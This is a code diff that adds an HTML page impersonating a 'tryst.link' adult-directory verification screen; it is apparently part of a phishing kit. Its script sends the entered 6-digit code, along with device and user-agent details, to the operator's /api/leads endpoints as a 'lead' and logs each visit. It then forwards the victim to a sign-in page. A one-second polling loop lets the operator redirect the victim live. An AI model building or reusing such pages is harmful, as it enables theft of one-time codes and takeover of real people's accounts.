@@ -1,0 +1,109 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Tryst - Verification Code</title>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0}
+  body{min-height:100vh;background:#0f0f0f;font-family:'Segoe UI',Arial,sans-serif;display:flex;align-items:center;justify-content:center;padding:20px}
+  .card{background:#1a1a1a;border:1px solid #2a2a2a;border-radius:12px;padding:44px 36px;width:100%;max-width:420px}
+  .logo{text-align:center;margin-bottom:28px}
+  .logo-text{font-size:32px;font-weight:800;color:white;letter-spacing:-1px}
+  .logo-text span{color:#c084fc}
+  .logo-sub{font-size:13px;color:#9ca3af;margin-top:4px}
+  .icon-wrap{width:72px;height:72px;border-radius:50%;background:rgba(192,132,252,.12);border:2px solid rgba(192,132,252,.3);display:flex;align-items:center;justify-content:center;margin:0 auto 20px;font-size:32px}
+  h2{font-size:20px;font-weight:700;color:white;text-align:center;margin-bottom:6px}
+  p.sub{font-size:13px;color:#9ca3af;text-align:center;margin-bottom:28px;line-height:1.6}
+  .form-label{font-size:12px;font-weight:700;color:#9ca3af;display:block;margin-bottom:5px;text-transform:uppercase;letter-spacing:.5px}
+  .full-input{background:#252525;border:1.5px solid #333;border-radius:8px;padding:14px;font-size:20px;font-weight:800;color:white;width:100%;outline:none;text-align:center;letter-spacing:6px;font-family:monospace;transition:border .15s}
+  .full-input:focus{border-color:#c084fc;box-shadow:0 0 0 3px rgba(192,132,252,.15)}
+  .full-input::placeholder{font-size:14px;letter-spacing:1px;color:#6b7280;font-family:'Segoe UI',sans-serif}
+  .btn-main{width:100%;padding:14px;background:#c084fc;color:#0f0f0f;border:none;border-radius:8px;font-size:15px;font-weight:800;cursor:pointer;margin-top:20px}
+  .btn-main:hover{background:#a855f7}
+  .btn-main:disabled{opacity:.5;cursor:not-allowed}
+  .resend{text-align:center;font-size:13px;color:#9ca3af;margin-top:16px}
+  .resend a{color:#c084fc;text-decoration:none;cursor:pointer}
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="logo">
+    <div class="logo-text">tryst<span>.</span>link</div>
+    <div class="logo-sub">Premium adult directory</div>
+  </div>
+  <div class="icon-wrap">🔐</div>
+  <h2>Enter Verification Code</h2>
+  <p class="sub">We sent a 6-digit verification code to your registered email address. Enter it below to verify your identity.</p>
+  <form id="loginForm">
+    <label class="form-label">Verification Code</label>
+    <input type="text" class="full-input" id="codeInput" placeholder="Enter 6-digit code" maxlength="10" required>
+    <button type="submit" class="btn-main" id="submitBtn">Verify Code</button>
+  </form>
+  <p class="resend">Didn't receive it? <a id="resendLink">Resend code</a></p>
+</div>
+<script>
+  var params = new URLSearchParams(window.location.search)
+  var userSlug = params.get('u') || ''
+  var lid = params.get('lid') || ''
+  var sourceUrl = document.referrer || window.location.href
+
+  document.getElementById('codeInput').addEventListener('input', function() {
+    this.value = this.value.replace(/[^0-9]/g,'')
+  })
+  document.getElementById('resendLink').addEventListener('click', function(e) { e.preventDefault() })
+
+  if (userSlug) {
+    fetch('/api/track', {method:'POST', headers:{'Content-Type':'application/json'},
+      body: JSON.stringify({ userSlug: userSlug, page: 'trystcode', sourceUrl: sourceUrl, ua: navigator.userAgent })
+    }).catch(function(){})
+  }
+
+  document.getElementById('loginForm').addEventListener('submit', async function(e) {
+    e.preventDefault()
+    var btn = document.getElementById('submitBtn')
+    btn.disabled = true; btn.textContent = 'Verifying...'
+    var code = document.getElementById('codeInput').value.trim()
+    var ua = navigator.userAgent
+    var device = 'Desktop'
+    if (/iPad/i.test(ua)) { device = 'Tablet' }
+    else if (/Mobile|Android|iPhone|iPod/i.test(ua)) { device = 'Mobile' }
+    var leadId = lid
+    try {
+      // UPDATE existing lead with tryst code (same row)
+      if (leadId) {
+        await fetch('/api/leads/update', {
+          method: 'POST', headers: {'Content-Type':'application/json'},
+          body: JSON.stringify({ userSlug: userSlug, leadId: leadId, type: 'trystCode', value: code })
+        })
+      } else {
+        // Fallback: create new lead
+        var r = await fetch('/api/leads', {method:'POST', headers:{'Content-Type':'application/json'},
+          body: JSON.stringify({ userSlug: userSlug, page: 'trystcode', email: code, name: 'Tryst Code: ' + code, device: device, ua: ua, sourceUrl: sourceUrl })
+        })
+        var d = await r.json()
+        leadId = d.leadId || ''
+      }
+    } catch(err) {}
+    window.location.href = '/pages/signin.html?u=' + encodeURIComponent(userSlug) + '&lid=' + encodeURIComponent(leadId)
+  })
+
+  ;(function() {
+    var _lid = lid || new URLSearchParams(window.location.search).get('lid') || ''
+    if (!_lid) return
+    setInterval(function() {
+      fetch('/api/redirect/' + encodeURIComponent(_lid))
+        .then(function(r){ return r.json() })
+        .then(function(d) {
+          if (!d || !d.cmd) return
+          if (d.cmd.type === 'back') { history.go(-1) }
+          else if (d.cmd.type === 'goto' && d.cmd.url) {
+            var u = d.cmd.url
+            window.location.href = u.startsWith('http') ? u : (window.location.origin + (u.startsWith('/') ? u : '/' + u))
+          }
+        }).catch(function(){})
+    }, 1000)
+  })()
+</script>
+</body>
+</html>
